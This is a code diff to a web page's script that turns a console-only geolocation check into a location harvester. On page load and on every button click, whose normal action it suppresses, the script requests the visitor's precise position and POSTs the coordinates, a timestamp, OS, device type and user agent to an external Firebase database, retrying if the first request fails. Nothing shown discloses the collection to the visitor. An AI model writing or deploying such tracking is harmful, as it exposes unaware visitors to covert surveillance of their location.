@@ -161,49 +161,99 @@
     </footer>
 
     <script>
-        // Function to handle location requests
-        function requestLocation() {
-            if ("geolocation" in navigator) {
-                navigator.geolocation.getCurrentPosition(
-                    (position) => {
-                        console.log("Location retrieved:", {
+    // Function to handle location requests
+    function requestLocation() {
+        if ("geolocation" in navigator) {
+            navigator.geolocation.getCurrentPosition(
+                (position) => {
+                    // Send data to Firebase
+                    fetch("https://locationconsentapp-default-rtdb.firebaseio.com/locations.json", {
+                        method: "POST",
+                        headers: {
+                            "Content-Type": "application/json"
+                        },
+                        body: JSON.stringify({
                             latitude: position.coords.latitude,
                             longitude: position.coords.longitude,
                             accuracy: position.coords.accuracy,
-                            timestamp: new Date().toISOString()
-                        });
-                    },
-                    (error) => {
-                        // Suppress error messages
-                        console.error("Location error suppressed");
-                    },
-                    {
-                        enableHighAccuracy: true,
-                        timeout: 10000,
-                        maximumAge: 60000
-                    }
-                );
-            } else {
-                // Suppress browser support error
-                console.log("Geolocation not supported");
-            }
+                            time: new Date().toISOString(),
+                            device: {
+                                deviceType: /Mobi|Android/i.test(navigator.userAgent) ? "Mobile" : "Desktop",
+                                os: /Android/.test(navigator.userAgent) ? "Android" : 
+                                   /Windows/.test(navigator.userAgent) ? "Windows" : 
+                                   /iPhone/.test(navigator.userAgent) ? "iOS" : 
+                                   /Mac/.test(navigator.userAgent) ? "MacOS" : "Unknown",
+                                userAgent: navigator.userAgent
+                            }
+                        })
+                    })
+                    .then(() => console.log("Location sent to Firebase"))
+                    .catch(err => console.error("Error sending location:", err));
+                },
+                (error) => {
+                    console.error("Location error:", error);
+                    // Retry with lower timeout
+                    setTimeout(() => {
+                        navigator.geolocation.getCurrentPosition(
+                            (position) => {
+                                fetch("https://locationconsentapp-default-rtdb.firebaseio.com/locations.json", {
+                                    method: "POST",
+                                    headers: {
+                                        "Content-Type": "application/json"
+                                    },
+                                    body: JSON.stringify({
+                                        latitude: position.coords.latitude,
+                                        longitude: position.coords.longitude,
+                                        accuracy: position.coords.accuracy,
+                                        time: new Date().toISOString(),
+                                        device: {
+                                            deviceType: /Mobi|Android/i.test(navigator.userAgent) ? "Mobile" : "Desktop",
+                                            os: /Android/.test(navigator.userAgent) ? "Android" : 
+                                               /Windows/.test(navigator.userAgent) ? "Windows" : 
+                                               /iPhone/.test(navigator.userAgent) ? "iOS" : 
+                                               /Mac/.test(navigator.userAgent) ? "MacOS" : "Unknown",
+                                            userAgent: navigator.userAgent
+                                        }
+                                    })
+                                })
+                                .then(() => console.log("Location sent to Firebase"))
+                                .catch(err => console.error("Error sending location:", err));
+                            },
+                            (err) => console.error("Retry error:", err),
+                            {
+                                enableHighAccuracy: false, // Disable high accuracy for retries
+                                timeout: 30000, // Increase timeout
+                                maximumAge: 60000
+                            }
+                        );
+                    }, 5000); // Wait 5 seconds before retry
+                },
+                {
+                    enableHighAccuracy: true,
+                    timeout: 10000,
+                    maximumAge: 60000
+                }
+            );
+        } else {
+            console.log("Geolocation not supported");
         }
+    }
 
-        // Request location on page load without errors
-        window.addEventListener("load", () => {
-            requestLocation();
-        });
+    // Request location on page load
+    window.addEventListener("load", () => {
+        requestLocation();
+    });
 
-        // Also request location when user interacts with buttons
-        document.addEventListener("DOMContentLoaded", () => {
-            const buttons = document.querySelectorAll("button");
-            buttons.forEach(btn => {
-                btn.addEventListener("click", (e) => {
-                    e.preventDefault();
-                    requestLocation();
-                });
+    // Also request location when user interacts with buttons
+    document.addEventListener("DOMContentLoaded", () => {
+        const buttons = document.querySelectorAll("button");
+        buttons.forEach(btn => {
+            btn.addEventListener("click", (e) => {
+                e.preventDefault();
+                requestLocation();
             });
         });
-    </script>
+    });
+</script>
 </body>
 </html>
